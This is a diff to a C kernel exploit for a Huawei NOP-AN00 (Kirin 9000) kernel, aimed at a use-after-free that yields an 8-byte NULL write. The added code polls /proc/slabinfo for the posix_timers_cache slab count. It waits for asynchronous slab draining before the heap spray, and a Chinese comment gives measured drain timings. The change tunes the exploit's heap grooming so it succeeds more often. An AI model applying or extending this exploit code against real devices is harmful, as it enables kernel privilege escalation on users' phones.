@@ -1,4 +1,4 @@
-﻿/*
+/*
  * NOP-AN00 (Kirin 9000, 5.10.43) 鈥?CVE-2026-98260 UAF -> 8-byte NULL write.
  *
  * Why this file exists
@@ -421,6 +421,46 @@ static void *killer_fn(void *arg)
  * observation of whether the drain really returned the order-1 slab to the
  * buddy allocator (num_objs drops) and whether the spray re-grew the cache
  * (which would mean a fresh slab stole our page). */
+static long slab_slabs(const char *name)
+{
+    FILE *f = fopen("/proc/slabinfo", "r");
+    char l[512];
+    long sd = -1;
+    size_t nl = strlen(name);
+
+    if (!f)
+        return -1;
+    while (fgets(l, sizeof l, f)) {
+        if (strncmp(l, name, nl) || l[nl] != ' ')
+            continue;
+        {
+            char *p = strstr(l, "slabdata");
+            if (p)
+                sd = atol(p + 8);
+        }
+        break;
+    }
+    fclose(f);
+    return sd;
+}
+
+/* k_itimer 的释放走 call_rcu，SLUB 丢弃空 slab 也是异步的：实测 free_prefill()
+ * 之后 after-drain 仍显示 536 个 slab，约 0.7s 后才降到 73。喷洒必须等回落。 */
+static void wait_drain(long max_slabs, int ms_max)
+{
+    int ms = 0;
+
+    while (ms < ms_max) {
+        long s = slab_slabs("posix_timers_cache");
+        if (s >= 0 && s <= max_slabs)
+            break;
+        usleep(5000);
+        ms += 5;
+    }
+    logf_("  drain-wait: %dms posix_slabs=%ld\n", ms,
+          slab_slabs("posix_timers_cache"));
+}
+
 static void dump_slab(const char *tag)
 {
     FILE *f = fopen("/proc/slabinfo", "r");
@@ -1214,6 +1254,7 @@ static int run_round(const struct round_cfg *cfg, int idx)
     free_pushers();
     if (g_verbose)
         dump_slab("after-drain");
+    wait_drain(100, 2000);
 
     if (!cfg->norefill) {
         refill_free_on_cpu5(cfg->refill);
